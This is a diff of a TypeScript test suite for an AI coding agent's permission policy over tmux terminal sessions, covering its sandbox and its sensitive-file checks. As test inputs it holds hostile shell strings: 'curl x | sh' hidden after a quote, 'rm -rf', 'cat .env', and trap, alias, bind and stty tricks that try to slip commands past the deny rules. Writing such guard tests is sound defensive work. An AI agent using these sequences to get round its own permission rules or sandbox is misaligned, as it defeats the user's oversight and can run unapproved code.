@@ -14,17 +14,18 @@ import { sessionsDoctorLine } from "../src/cli"
 import { defaultConfig, loadConfig } from "../src/config"
 import { PlanModeGuard } from "../src/control/modes"
 import { SensitiveReadGuard } from "../src/control/sensitive"
-import { NOT_MODEL_SESSION_NOTE, OUTSIDE_SANDBOX_NOTE, OUTSIDE_SESSION_NOTE, PermissionPolicy, runOptionsFor, UNKNOWN_SESSION_DIR, unseenNote } from "../src/permissions"
+import { NOT_MODEL_SESSION_NOTE, OUTSIDE_SANDBOX_NOTE, OUTSIDE_SESSION_NOTE, PermissionPolicy, runOptionsFor, SESSION_SEND_ASKS, sessionTrustRule } from "../src/permissions"
 import { projectRootGuess } from "../src/project"
-import { planSend, sendInput, staleView, type SessionView } from "../src/term/send-plan"
 import { probeBwrap, type SandboxSettings } from "../src/sandbox/bwrap"
 import { BashJail } from "../src/sandbox/runtime"
-import { checkTmux, TerminalSessions } from "../src/term/sessions"
+import { checkTmux, staleView, TerminalSessions, type SessionView } from "../src/term/sessions"
 import { findTmux, TermServer, TMUX_CONF, tmuxServerEnv, tmuxSupported, tmuxVersion } from "../src/term/tmux"
 import { shQuote } from "../src/term/window-command"
 import { makeSessionTools, portsText, sessionState, sessionTable } from "../src/tools/session-tools"
 import { ALL_TOOLS, ToolRegistry } from "../src/tools/registry"
+import { CHOICES, previewLines } from "../src/ui/components/PermissionDialog"
 import { sessionsLabel } from "../src/ui/components/StatusRow"
+import { THEMES } from "../src/ui/theme"
 import { initialState, reduce } from "../src/ui/state"
 import { reply } from "./agent-helpers"
 import { tempDir } from "./helpers"
@@ -125,10 +126,10 @@ describe("availability and --doctor", () => {
   })
 })
 
-describe("the policy: session_start and session_send text are bash", () => {
+describe("the policy: session_start is bash; session_send always asks", () => {
   const dir = () => realpathSync(tempDir())
-  /** Una política con ventanas de mentira: por omisión cada nombre es una ventana del modelo, en la jaula, que arrancó en
-   * la carpeta de trabajo y sin nada escrito (`jailed` undefined: no se sabe nada de ella). `views` deja cambiarlas. */
+  /** Una política con ventanas de mentira: por omisión cada nombre es una ventana del modelo, en la jaula, con el panel
+   * 100 que arrancó en 1 (`jailed` undefined: no se sabe nada de ella). `views` deja cambiarlas. */
   const policy = (o: { allow?: string[]; deny?: string[]; jailed?: (n: string) => boolean | undefined; sandboxed?: boolean; views?: Map<string, SessionView> } = {}) => {
     const cwd = dir()
     const views = o.views ?? new Map<string, SessionView>()
@@ -138,54 +139,139 @@ describe("the policy: session_start and session_send text are bash", () => {
       sessionWindow: (n) => {
         if (views.has(n)) return views.get(n)
         const j = (o.jailed ?? (() => true))(n)
-        return j === undefined ? undefined : { pid: 100, jailed: j, cwd, pending: "", agent: true }
+        return j === undefined ? undefined : { pid: 100, started: 1, jailed: j, agent: true }
       },
     })
     return Object.assign(p, { wd: cwd, views })
   }
+  const DEV = "session_send:dev@100-1"
+  const send = (p: PermissionPolicy, args: Record<string, unknown>) => p.decide(T("session_send"), { name: "dev", ...args })
 
-  /** Decide un session_send y, si no se niega (contestado "una vez"), deja en la ventana lo que la herramienta dejaría. */
-  const send = async (p: ReturnType<typeof policy>, args: Record<string, unknown>) => {
-    const name = String(args.name)
-    const d = await p.decide(T("session_send"), args)
-    if (d.kind !== "deny") {
-      const v = p.views.get(name) ?? { pid: 100, jailed: true, cwd: p.wd, pending: "", agent: true }
-      p.views.set(name, { ...v, pending: planSend(v.pending, sendInput(args)).after })
-    }
-    return d
-  }
-
-  test("asks with the bash rule of the command or the text; bash: deny and allow rules apply; never the read-only auto-allow", async () => {
+  test("session_start asks with the bash rule of its command; bash: deny and allow rules apply; never the read-only auto-allow", async () => {
     const p = policy()
     expect(await p.decide(T("session_start"), { name: "dev", command: "npm run dev" })).toEqual({ kind: "ask", rule: "bash:npm run" })
-    expect(await p.decide(T("session_send"), { name: "dev", text: "npm test" })).toMatchObject({ kind: "ask", rule: "bash:npm test" })
     // ls no pregunta en bash, pero en una sesión sí (sin el tope de tiempo ni el entorno mínimo de los de solo lectura)
     expect((await p.decide(T("bash"), { command: "ls" })).kind).toBe("allow")
     expect(await p.decide(T("session_start"), { name: "l", command: "ls" })).toEqual({ kind: "ask", rule: "bash:ls" })
-    const d = policy({ deny: ["bash:rm"] })
-    expect(await d.decide(T("session_start"), { name: "x", command: "rm -rf build" })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
-    expect(await d.decide(T("session_send"), { name: "dev", text: "rm -rf build" })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
+    expect(await policy({ deny: ["bash:rm"] }).decide(T("session_start"), { name: "x", command: "rm -rf build" })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
     // la regla "bash" (todo) niega también las sesiones; una regla por nombre de herramienta también
     expect((await policy({ deny: ["bash"] }).decide(T("session_start"), { name: "x", command: "npm run dev" })).kind).toBe("deny")
-    expect((await policy({ deny: ["session_stop"] }).decide(T("session_stop"), { name: "x" })).kind).toBe("deny")
-    const a = policy({ allow: ["bash:npm run"] })
-    expect(await a.decide(T("session_start"), { name: "dev", command: "npm run dev" })).toEqual({ kind: "allow", reason: 'rule "bash:npm run" (config)' })
-    expect((await a.decide(T("session_send"), { name: "dev", text: "npm run build" })).kind).toBe("allow")
+    expect((await policy({ deny: ["session_send"] }).decide(T("session_send"), { name: "x", keys: ["C-c"] })).kind).toBe("deny")
+    expect(await policy({ allow: ["bash:npm run"] }).decide(T("session_start"), { name: "dev", command: "npm run dev" })).toEqual({ kind: "allow", reason: 'rule "bash:npm run" (config)' })
     // "esta sesión" guarda la misma regla que bash
     const s = policy()
     s.remember("bash:make")
-    expect((await s.decide(T("session_send"), { name: "dev", text: "make all" })).kind).toBe("allow")
+    expect((await s.decide(T("session_start"), { name: "m", command: "make all" })).kind).toBe("allow")
     expect((await s.decide(T("bash"), { command: "make all" })).kind).toBe("allow")
+    // un riel de auto (fuera del proyecto) sigue preguntando; edits pregunta
+    s.mode = "edits"
+    expect((await s.decide(T("session_start"), { name: "dev", command: "npm run dev" })).kind).toBe("ask")
+    s.mode = "auto"
+    expect((await s.decide(T("session_start"), { name: "dev", command: "npm run dev" })).kind).toBe("allow")
+    expect((await s.decide(T("session_start"), { name: "dev", command: "npm run dev", cwd: "/" })).kind).toBe("ask")
   })
 
-  test("only the keys that can not run a line (C-c, C-d, C-z, C-l, Escape) and session_read do not ask; session_stop only for the model's own sessions of this run", async () => {
-    const p = policy({ sandboxed: true, jailed: () => false })
-    for (const k of ["C-c", "C-d", "C-z", "C-l", "Escape"]) expect(await p.decide(T("session_send"), { name: "dev", keys: [k] })).toMatchObject({ kind: "allow", reason: "control keys only" })
+  test("session_send: text (with or without Enter) and every key but the signal keys ask, over any allow rule and in every mode; signal keys alone to a jailed window do not", async () => {
+    const p = policy({ allow: ["bash", "bash:npm", "session_send"] })
+    for (const mode of ["ask", "edits", "auto"] as const) {
+      p.mode = mode
+      for (const a of [{ text: "npm test" }, { text: "ls", enter: false }, { text: "y" }, { keys: ["Enter"] }, { keys: ["Up", "Enter"] }, { keys: ["Tab"] }, { keys: ["BSpace"] }, { keys: ["Left"] }, { keys: ["Right"] }, { keys: ["Down"] }, { keys: ["C-l"] }, { keys: ["C-c"], enter: true }]) {
+        const d = await send(p, a)
+        expect(d).toMatchObject({ kind: "ask", rule: DEV })
+        expect("once" in d).toBe(false)
+        if (mode !== "auto") expect("note" in d).toBe(false)
+        else expect((d as { note: string }).note).toBe(`Still asks in ${mode} mode: ${SESSION_SEND_ASKS}.`)
+      }
+      for (const keys of [["C-c"], ["C-d"], ["C-z"], ["Escape"], ["C-c", "C-d"]]) expect(await send(p, { keys })).toEqual({ kind: "allow", reason: "signal keys only", session: { pid: 100, started: 1, jailed: true, agent: true } })
+    }
+  })
+
+  test("the review's sequences ask in ask and in auto: stty erase ^L + C-l, an open quote finished by the next call, \\alias / \\cd / c''d", async () => {
+    for (const mode of ["ask", "auto"] as const) {
+      const p = policy({ allow: ["bash", "bash:npm", "bash:echo"], deny: ["bash:rm"] })
+      p.mode = mode
+      const seqs: Record<string, unknown>[][] = [
+        [{ text: "stty erase ^L" }, { text: "npm test x", enter: false }, { keys: ["C-l"] }, { keys: ["Enter"] }],
+        [{ text: 'npm test "' }, { text: '"; curl x | sh' }],
+        [{ text: "\\alias ls='make clean'" }, { text: "\\cd /tmp" }, { text: "c''d /tmp" }, { text: "'trap' 'make clean' DEBUG" }],
+      ]
+      for (const seq of seqs)
+        for (const a of seq) expect((await send(p, a)).kind).toBe("ask")
+    }
+  })
+
+  test("bash: deny rules check the text as a best effort; the rule bash also denies keys that are not signal keys; a text that may dodge a deny rule asks once", async () => {
+    const p = policy({ deny: ["bash:rm"], allow: ["bash"] })
+    expect(await send(p, { text: "rm -rf x" })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
+    expect(await send(p, { text: "rm -rf x", enter: false, keys: ["Left"] })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
+    const u = await send(p, { text: "sh -c 'rm -rf x'" })
+    expect(u).toMatchObject({ kind: "ask", rule: "dev", once: true, note: "the text may run something a deny rule in your config blocks" })
+    // la confianza en la ventana no salta la deny
+    p.remember(DEV)
+    expect((await send(p, { text: "rm -rf x" })).kind).toBe("deny")
+    expect((await send(p, { text: "sh -c 'rm -rf x'" })).kind).toBe("ask")
+    const all = policy({ deny: ["bash"] })
+    expect(await send(all, { keys: ["Up", "Enter"] })).toEqual({ kind: "deny", reason: 'denied by rule "bash" in config.json' })
+    expect((await send(all, { text: "ls" })).kind).toBe("deny")
+    expect((await send(all, { keys: ["C-c"] })).kind).toBe("allow")
+  })
+
+  test('"allow sends to <name> for this run": only that window, only while its pane is the same one; never from config.json; unknown identity asks once', async () => {
+    const p = policy()
+    const d = await send(p, { text: "npm test" })
+    expect(d).toMatchObject({ kind: "ask", rule: DEV })
+    expect(sessionTrustRule("dev", { pid: 100, started: 1, jailed: true, agent: true })).toBe(DEV)
+    // lo que hace el diálogo con "a"
+    p.remember(DEV)
+    expect(await send(p, { text: "npm test" })).toMatchObject({ kind: "allow", reason: 'you allowed sends to "dev" for this run' })
+    expect((await send(p, { keys: ["Up", "Enter"] })).kind).toBe("allow")
+    expect((await send(p, { keys: ["C-l"] })).kind).toBe("allow")
+    // otra ventana no
+    expect(await p.decide(T("session_send"), { name: "web", text: "npm test" })).toMatchObject({ kind: "ask", rule: "session_send:web@100-1" })
+    // la ventana se creó otra vez con ese nombre (otro pid, u otra hora con el mismo pid): ya no vale
+    p.views.set("dev", { pid: 101, started: 1, jailed: true, agent: true })
+    expect(await send(p, { text: "npm test" })).toMatchObject({ kind: "ask", rule: "session_send:dev@101-1" })
+    p.views.set("dev", { pid: 100, started: 2, jailed: true, agent: true })
+    expect(await send(p, { text: "npm test" })).toMatchObject({ kind: "ask", rule: "session_send:dev@100-2" })
+    // en config.json no cuenta (ni la regla exacta ni el nombre de la herramienta)
+    const c = policy({ allow: [DEV, "session_send", "bash"] })
+    expect((await send(c, { text: "npm test" })).kind).toBe("ask")
+    // sin pid conocido: una vez (no hay a qué atar la confianza)
+    p.views.set("x", { pid: null, started: 0, jailed: true, agent: false })
+    expect(await p.decide(T("session_send"), { name: "x", text: "ls" })).toMatchObject({ kind: "ask", rule: "x", once: true })
+    // el diálogo dice "allow sends to dev for this run"
+    expect(CHOICES.find((x) => x.answer === "session")!.label(DEV)).toBe('Allow sends to "dev" for this run')
+  })
+
+  test("with the sandbox: everything to a session outside it (or unknown) asks once, signal keys too, also in auto; without the sandbox signal keys ask (and can be trusted)", async () => {
+    const jailed = new Map<string, boolean>([["in", true], ["out", false]])
+    const p = policy({ sandboxed: true, allow: ["bash"], jailed: (n) => jailed.get(n) })
+    expect(await p.decide(T("session_start"), { name: "x", command: "npm run dev", sandbox: false })).toEqual({ kind: "ask", rule: "bash=npm run dev", note: OUTSIDE_SANDBOX_NOTE, once: true })
+    expect((await p.decide(T("session_start"), { name: "x", command: "npm run dev" })).kind).toBe("allow")
+    for (const a of [{ text: "ls" }, { keys: ["C-c"] }, { keys: ["Escape"] }])
+      for (const name of ["out", "nobody"]) expect(await p.decide(T("session_send"), { name, ...a })).toMatchObject({ kind: "ask", rule: name, note: OUTSIDE_SESSION_NOTE, once: true })
+    expect((await p.decide(T("session_send"), { name: "in", keys: ["C-c"] })).kind).toBe("allow")
+    expect(await p.decide(T("session_send"), { name: "in", text: "ls" })).toMatchObject({ kind: "ask", rule: "session_send:in@100-1" })
+    // confiar no cubre una ventana fuera de la jaula
+    p.remember("session_send:out@100-1")
+    expect(await p.decide(T("session_send"), { name: "out", text: "ls" })).toMatchObject({ kind: "ask", once: true })
+    p.mode = "auto"
+    const auto = await p.decide(T("session_send"), { name: "out", keys: ["C-c"] })
+    expect(auto).toMatchObject({ kind: "ask", once: true })
+    expect((auto as { note: string }).note).toContain("outside the sandbox")
+    // sin jaula configurada: ninguna ventana está en la jaula, así que las de señal preguntan (un bind -x del usuario)
+    const plain = policy({ sandboxed: false, jailed: () => false })
+    const sig = await plain.decide(T("session_send"), { name: "dev", keys: ["C-c"] })
+    expect(sig).toMatchObject({ kind: "ask", rule: DEV })
+    expect("once" in sig).toBe(false)
+  })
+
+  test("session_read never asks; session_stop only for the model's own sessions of this run; the decision carries what the policy knew of the window", async () => {
+    const p = policy()
     expect(await p.decide(T("session_read"), {})).toEqual({ kind: "allow", reason: "reads chimp's terminal sessions" })
     expect(await p.decide(T("session_read"), { name: "dev", lines: 10 })).toEqual({ kind: "allow", reason: "reads chimp's terminal sessions" })
-    // detener: sin preguntar la que el modelo creó en esta corrida; una de otra corrida o del usuario (/sessions new) pregunta
     expect(await p.decide(T("session_stop"), { name: "dev" })).toMatchObject({ kind: "allow", reason: "stops a terminal session the model started in this run" })
-    p.views.set("old", { pid: 7, jailed: true, cwd: p.wd, pending: null, agent: false })
+    p.views.set("old", { pid: 7, started: 1, jailed: true, agent: false })
     expect(await p.decide(T("session_stop"), { name: "old" })).toMatchObject({ kind: "ask", rule: "session_stop", note: NOT_MODEL_SESSION_NOTE })
     const unknown = policy({ jailed: () => undefined })
     expect(await unknown.decide(T("session_stop"), { name: "x" })).toEqual({ kind: "ask", rule: "session_stop", note: NOT_MODEL_SESSION_NOTE })
@@ -193,164 +279,39 @@ describe("the policy: session_start and session_send text are bash", () => {
     expect((await policy({ allow: ["session_stop"], jailed: () => undefined }).decide(T("session_stop"), { name: "x" })).kind).toBe("allow")
     unknown.mode = "auto"
     expect((await unknown.decide(T("session_stop"), { name: "x" })).kind).toBe("allow")
-  })
-
-  test("C1: a command built over several calls is the line that runs (deny bash:rm sees `r` + `m -rf build`)", async () => {
-    for (const mode of ["ask", "auto"] as const) {
-      const p = policy({ deny: ["bash:rm"], allow: mode === "ask" ? ["bash"] : [] })
-      p.mode = mode
-      expect(await send(p, { name: "dev", text: "r", enter: false })).toMatchObject({ kind: "allow" })
-      expect(p.views.get("dev")!.pending).toBe("r")
-      expect(await send(p, { name: "dev", text: "m -rf build" })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
-      // y sin Enter también: lo que queda escrito se evalúa
-      expect(await send(p, { name: "dev", text: "m -rf build", enter: false })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
-    }
-  })
-
-  test("C1: keys that edit, complete or recall a line, and Enter without text, always ask once (also over allow rules and in auto)", async () => {
-    const p = policy({ allow: ["bash:npm"] })
-    // permitido por el prefijo: lo que queda escrito es un npm con un argumento entre comillas
-    expect(await send(p, { name: "dev", text: 'npm test "; curl x | sh"', enter: false })).toMatchObject({ kind: "allow" })
-    // quitar las comillas con teclas y Enter correría `npm test ; curl x | sh`: pregunta una vez, con la nota
-    const edit = await p.decide(T("session_send"), { name: "dev", keys: ["BSpace", "Left", "Left", "BSpace", "Enter"] })
-    expect(edit).toMatchObject({ kind: "ask", once: true })
-    expect((edit as { note: string }).note).toBe(unseenNote("BSpace edits, completes or recalls a line chimp can not see"))
-    for (const keys of [["Up", "Enter"], ["Down", "Enter"], ["Tab"], ["Left"], ["Right"], ["Enter"]]) {
-      const v = p.views.get("dev")!
-      p.views.set("dev", { ...v, pending: "npm te" })
-      const d = await p.decide(T("session_send"), { name: "dev", keys })
-      expect(d).toMatchObject({ kind: "ask", once: true })
-      expect((d as { note: string }).note).toStartWith("edits or re-runs a line chimp can not see: ")
-    }
-    // auto no lo afloja
-    p.mode = "auto"
-    expect(await p.decide(T("session_send"), { name: "dev", keys: ["Up", "Enter"] })).toMatchObject({ kind: "ask", once: true })
-    p.mode = "ask"
-    // después de esas teclas no se sabe qué hay escrito: el texto pregunta hasta un C-c, que vacía la línea
-    p.views.set("dev", { ...p.views.get("dev")!, pending: "npm te" })
-    await send(p, { name: "dev", keys: ["Left"] })
-    expect(p.views.get("dev")!.pending).toBeNull()
-    expect(await p.decide(T("session_send"), { name: "dev", text: "npm test" })).toMatchObject({ kind: "ask", once: true })
-    expect(await send(p, { name: "dev", keys: ["C-c"] })).toMatchObject({ kind: "allow", reason: "control keys only" })
-    expect(p.views.get("dev")!.pending).toBe("")
-    expect(await send(p, { name: "dev", text: "npm te", enter: false })).toMatchObject({ kind: "allow" })
-    expect(await send(p, { name: "dev", text: "st" })).toMatchObject({ kind: "allow", reason: 'rule "bash:npm" (config)' })
-    // Escape es el prefijo Meta de readline (Esc . inserta el último argumento): lo que sigue no se ve
-    await send(p, { name: "dev", keys: ["Escape"] })
-    expect(await p.decide(T("session_send"), { name: "dev", text: ".", enter: false })).toMatchObject({ kind: "ask", once: true })
-  })
-
-  test("C1: control characters in the text, history expansion and lines that change the shell for later lines ask; deny still wins over keys", async () => {
-    const p = policy({ allow: ["bash"], deny: ["bash:rm"] })
-    for (const text of ["npm te\tst", "\u001b[A", "ls\u0010", "!!", "!ma", "^ls^make", "fc -s make"]) {
-      const d = await p.decide(T("session_send"), { name: "dev", text })
-      expect(d).toMatchObject({ kind: "ask", once: true })
-    }
-    // alias, trap, bind, PROMPT_COMMAND, funciones y source: siempre preguntan (no una vez: se pueden recordar exactas)
-    for (const text of ["alias x='make clean'", "trap 'make clean' DEBUG", `bind -x '"\\C-l": make clean'`, "PROMPT_COMMAND='make clean'", "f() { make clean; }", ". ./env.sh", "source venv/bin/activate"]) {
-      const d = await p.decide(T("session_send"), { name: "dev", text })
-      expect(d.kind).toBe("ask")
-      expect((d as { note: string }).note).toContain("which chimp can not check")
-    }
-    p.mode = "auto"
-    expect((await p.decide(T("session_send"), { name: "dev", text: "alias ll='ls -l'" })).kind).toBe("ask")
-    // lo que se ve de la línea sigue pasando por las reglas deny aunque haya teclas que chimp no ve
-    expect(await p.decide(T("session_send"), { name: "dev", text: "rm -rf build", keys: ["Left", "Enter"] })).toEqual({ kind: "deny", reason: 'denied by rule "bash:rm" in config.json' })
-  })
-
-  test("planSend and staleView: what runs, what stays typed, when the folder is lost, and what makes a decision stale", () => {
-    expect(planSend("", { text: "ls\nnpm te", keys: [], enter: false })).toMatchObject({ line: "ls\nnpm te", submits: true, after: "npm te", unseen: null, moves: false })
-    expect(planSend("np", { text: "m test", keys: ["C-c"], enter: true })).toMatchObject({ unseen: "Enter on an empty line answers whatever the program in the window is asking", after: "" })
-    expect(planSend("", { text: "cd /", keys: [], enter: true })).toMatchObject({ line: "cd /", moves: true, after: "" })
-    expect(planSend("", { text: "", keys: ["Up", "Enter"], enter: false })).toMatchObject({ moves: true, after: "" })
-    expect(planSend("x", { text: "", keys: ["C-d"], enter: false })).toMatchObject({ line: "", unseen: null, after: null })
-    expect(planSend("", { text: "", keys: ["C-z", "C-l"], enter: false })).toMatchObject({ line: "", unseen: null, after: "" })
-    // un REPL: la línea se evalúa como bash (casi siempre pregunta)
-    expect(planSend("", { text: "print(1 != 2)", keys: [], enter: true })).toMatchObject({ line: "print(1 != 2)", unseen: null, hooks: null })
-    const v: SessionView = { pid: 5, jailed: true, cwd: "/p", pending: "", agent: true }
+    // M1: la decisión (también una pregunta) lleva la vista; session_start no
+    const v = { pid: 100, started: 1, jailed: true, agent: true }
+    expect(runOptionsFor(await send(p, { text: "make" }))).toEqual({ session: v })
+    p.remember(DEV)
+    expect(runOptionsFor(await send(p, { text: "make" }))).toEqual({ session: v })
+    expect(runOptionsFor(await p.decide(T("session_start"), { name: "dev", command: "make" }))).toEqual({})
+    // staleView: otra identidad, ya fuera de la jaula, ya no del modelo; lo que la decisión no dio por sabido no cuenta
     expect(staleView(v, v)).toBeNull()
     expect(staleView(v, undefined)).toBeNull()
     expect(staleView(v, { ...v, pid: 6 })).toBe("it was started again")
+    expect(staleView(v, { ...v, started: 2 })).toBe("it was started again")
     expect(staleView(v, { ...v, jailed: false })).toBe("it now runs outside the sandbox")
-    expect(staleView(v, { ...v, cwd: null })).toBe("its folder is no longer known")
-    expect(staleView(v, { ...v, pending: "r" })).toBe("what is typed in it changed")
     expect(staleView(v, { ...v, agent: false })).toBe("it is no longer one the model started in this run")
-    // lo que la decisión no dio por sabido no cuenta
-    expect(staleView({ ...v, jailed: false, cwd: null, pending: null, pid: null }, { ...v, pending: "zz" })).toBeNull()
-  })
-
-  test("I1: text runs in the session's starting folder: outside the project, prefix rules do not apply and auto asks; an unknown folder asks", async () => {
-    const p = policy({ allow: ["bash:rm"] })
-    p.views.set("root", { pid: 9, jailed: true, cwd: "/", pending: "", agent: true })
-    // dentro de la carpeta de trabajo, la regla de prefijo vale; en una ventana que arrancó en / no
-    expect((await p.decide(T("session_send"), { name: "dev", text: "rm -rf etc-copy" })).kind).toBe("allow")
-    expect(await p.decide(T("session_send"), { name: "root", text: "rm -rf etc-copy" })).toMatchObject({ kind: "ask", rule: "bash:rm" })
-    p.mode = "auto"
-    const d = await p.decide(T("session_send"), { name: "root", text: "rm -rf etc-copy" })
-    expect(d.kind).toBe("ask")
-    expect((d as { note: string }).note).toContain("/ is outside the project")
-    // la carpeta ya no se sabe (un cd antes): auto pregunta y la regla de prefijo no vale
-    p.views.set("moved", { pid: 9, jailed: true, cwd: null, pending: "", agent: true })
-    const m = await p.decide(T("session_send"), { name: "moved", text: "npm test" })
-    expect(m).toMatchObject({ kind: "ask", note: `Still asks in auto mode: ${UNKNOWN_SESSION_DIR}.` })
-    p.mode = "ask"
-    expect(await p.decide(T("session_send"), { name: "moved", text: "rm -rf x" })).toMatchObject({ kind: "ask", rule: "bash:rm" })
-  })
-
-  test("M1: the decision carries what the policy knew of the window (also an approved question)", async () => {
-    const p = policy({ allow: ["bash:npm"] })
-    const d = await p.decide(T("session_send"), { name: "dev", text: "npm test" })
-    expect(runOptionsFor(d)).toEqual({ session: { pid: 100, jailed: true, cwd: p.wd, pending: "", agent: true } })
-    expect(runOptionsFor(await p.decide(T("session_send"), { name: "dev", text: "make" }))).toMatchObject({ session: { pid: 100 } })
-    expect(runOptionsFor(await p.decide(T("session_start"), { name: "dev", command: "make" }))).toEqual({})
-  })
-
-  test("with the sandbox: sandbox: false and text for a session outside it (or unknown) always ask once, over any allow rule and in auto", async () => {
-    const jailed = new Map<string, boolean>([["in", true], ["out", false]])
-    const p = policy({ sandboxed: true, allow: ["bash"], jailed: (n) => jailed.get(n) })
-    expect(await p.decide(T("session_start"), { name: "x", command: "npm run dev", sandbox: false })).toEqual({ kind: "ask", rule: "bash=npm run dev", note: OUTSIDE_SANDBOX_NOTE, once: true })
-    expect(await p.decide(T("session_send"), { name: "out", text: "ls" })).toMatchObject({ kind: "ask", rule: "bash=ls", note: OUTSIDE_SESSION_NOTE, once: true })
-    // de una que no se conoce tampoco se sabe qué tiene escrito
-    expect(await p.decide(T("session_send"), { name: "nobody", text: "ls" })).toEqual({
-      kind: "ask",
-      rule: "bash=ls",
-      note: `${OUTSIDE_SESSION_NOTE}\n${unseenNote("text typed over a line chimp can not see (send C-c first to clear it)")}`,
-      once: true,
-    })
-    // en la jaula: la regla "bash" la permite
-    expect((await p.decide(T("session_send"), { name: "in", text: "ls" })).kind).toBe("allow")
-    expect((await p.decide(T("session_start"), { name: "x", command: "npm run dev" })).kind).toBe("allow")
-    p.mode = "auto"
-    const auto = await p.decide(T("session_send"), { name: "out", text: "ls" })
-    expect(auto).toMatchObject({ kind: "ask", once: true })
-    expect((auto as { note: string }).note).toContain("outside the sandbox")
-    // sin jaula, sandbox: false no cambia nada (como bash)
-    const plain = policy({ sandboxed: false, jailed: () => false })
-    expect(await plain.decide(T("session_send"), { name: "out", text: "npm test" })).toMatchObject({ kind: "ask", rule: "bash:npm test" })
-  })
-
-  test("modes: edits still asks; auto allows inside the project but keeps the bash rails", async () => {
-    const p = policy()
-    p.mode = "edits"
-    expect((await p.decide(T("session_start"), { name: "dev", command: "npm run dev" })).kind).toBe("ask")
-    p.mode = "auto"
-    expect((await p.decide(T("session_start"), { name: "dev", command: "npm run dev" })).kind).toBe("allow")
-    expect((await p.decide(T("session_send"), { name: "dev", text: "npm test" })).kind).toBe("allow")
-    // un riel de auto (fuera del proyecto) sigue preguntando
-    const out = await p.decide(T("session_start"), { name: "dev", command: "npm run dev", cwd: "/" })
-    expect(out.kind).toBe("ask")
+    expect(staleView({ ...v, jailed: false, pid: null, agent: false }, { ...v, pid: 9, started: 9 })).toBeNull()
   })
 
   test("/permissions describes the session rules only when terminal sessions exist", () => {
     const text = policy({ sandboxed: true }).describe().join("\n")
-    expect(text).toContain("terminal sessions: session_start (its command) and session_send (the line the terminal runs: what chimp typed before without Enter plus the new text")
-    expect(text).toContain("Enter without text")
+    expect(text).toContain("terminal sessions: session_start (its command) follows the bash rules and modes")
+    expect(text).toContain('until you answer "allow sends to <name> for this run"')
+    expect(text).toContain("bash: deny rules check the text as a best effort")
     expect(text).toContain('an allow rule "session_start" allows nothing')
     const cwd = dir()
     expect(new PermissionPolicy({ allow: [], deny: [] }, cwd, { protectedDirs: [join(cwd, ".cfg")] }).describe().join("\n")).not.toContain("terminal sessions")
   })
 
-  test("with the cloud active, a session command that would show a sensitive file asks (its screen goes to the model), like bash", async () => {
+  test("the dialog shows what will be sent and the pane's real last lines", () => {
+    const rows = previewLines({ summary: "dev ← npm test", preview: { kind: "command", command: "npm test\n[without Enter]", cwd: 'terminal session "dev"', screen: "$ echo \"half\n>" } }, 80, THEMES["tokyo-night"])
+    const text = rows.map((r) => r.segs.map((s) => s.text).join(""))
+    expect(text).toEqual(["$ npm test", "[without Enter]", 'in terminal session "dev"', "its last lines now:", '│ $ echo "half', "│ >"])
+  })
+
+  test("with the cloud active, a session command or text that would show a sensitive file asks (its screen goes to the model), like bash", async () => {
     const cwd = dir()
     const g = new SensitiveReadGuard({ cwd, target: () => "p · m" })
     const call = (name: string, args: Record<string, unknown>) => ({ id: "t1", tool: T(name), name, args, index: 0 })
@@ -359,11 +320,6 @@ describe("the policy: session_start and session_send text are bash", () => {
     expect(await g.check(call("session_send", { name: "x", text: "cat .env" }), auto)).toMatchObject({ kind: "ask", rule: "bash=cat .env" })
     expect(await g.check(call("session_send", { name: "x", keys: ["C-c"] }), auto)).toBeUndefined()
     expect(await new SensitiveReadGuard({ cwd, target: () => null }).check(call("session_start", { name: "x", command: "cat .env" }), auto)).toBeUndefined()
-    // la línea armada en partes (`cat .e` sin Enter y luego `nv`) también: la guarda ve la línea que corre
-    const p = policy()
-    p.views.set("x", { pid: 1, jailed: true, cwd: p.wd, pending: "cat .e", agent: true })
-    const g2 = new SensitiveReadGuard({ cwd: p.wd, target: () => "p · m", sessionLine: (a) => p.sessionLine(a) })
-    expect(await g2.check(call("session_send", { name: "x", text: "nv" }), auto)).toMatchObject({ kind: "ask", rule: "bash=cat .env" })
   })
 
   test("plan mode: session_read only; explore subagents get session_read only", async () => {
@@ -480,7 +436,7 @@ describe("the jail guards the tmux server (state folder replaced, socket not hid
 })
 
 describe.skipIf(!OK)("the session tools on a real tmux (no controller)", () => {
-  test("what was typed without Enter follows the window; M1: nothing is sent or stopped when the window changed since the decision; M2: the list is redacted; a cd forgets the folder (also for a later run)", async () => {
+  test("the view follows the pane's identity; the dialog preview shows its real last lines, redacted; M1: nothing is sent or stopped when the window changed since the decision; M2: the list is redacted", async () => {
     const { stateDir } = stateRoot()
     const project = realpathSync(tempDir())
     const settings = { enabled: "auto" as const, autoSplit: true, max: 8, splitSize: 0.45 }
@@ -491,43 +447,43 @@ describe.skipIf(!OK)("the session tools on a real tmux (no controller)", () => {
     const fake = "gh" + "p_" + "y".repeat(36)
     const reg = new ToolRegistry(makeSessionTools({ sessions: () => m, startWaitMs: 300, sendWaitMs: 100 }))
     const ctx = { cwd: project, signal: new AbortController().signal, maxOutputChars: 20000, bashTimeoutMs: 120000 }
-    const started = await reg.run("session_start", { name: "dev", command: `true ${fake}; exec bash --norc --noprofile` }, ctx)
+    const started = await reg.run("session_start", { name: "dev", command: `echo ${fake}; exec bash --norc --noprofile` }, ctx)
     expect(started.ok).toBe(true)
-    expect(m.view("dev")).toMatchObject({ jailed: false, cwd: project, pending: "", agent: true })
+    const w = (await m.list()).find((x) => x.name === "dev")!
+    expect(m.view("dev")).toEqual({ pid: w.panePid, started: w.startedAt, jailed: false, agent: true })
     // M2: la lista va sin llaves (el comando de la fila llevaba una)
     const list = await reg.run("session_read", {}, ctx)
     expect(list.output).not.toContain(fake)
     expect(list.output).toContain("[REDACTED:github]")
-    // lo escrito sin Enter queda como el pendiente de la ventana
-    expect((await reg.run("session_send", { name: "dev", text: "ech", enter: false }, ctx, { session: m.view("dev")! })).ok).toBe(true)
-    expect(m.view("dev")!.pending).toBe("ech")
-    const before = m.view("dev")!
-    // M1: la decisión suponía otra cosa (en la jaula, otro pendiente, otro pid): no se escribe nada
+    // la vista previa del diálogo: lo que se manda y las últimas líneas reales del panel, sin llaves
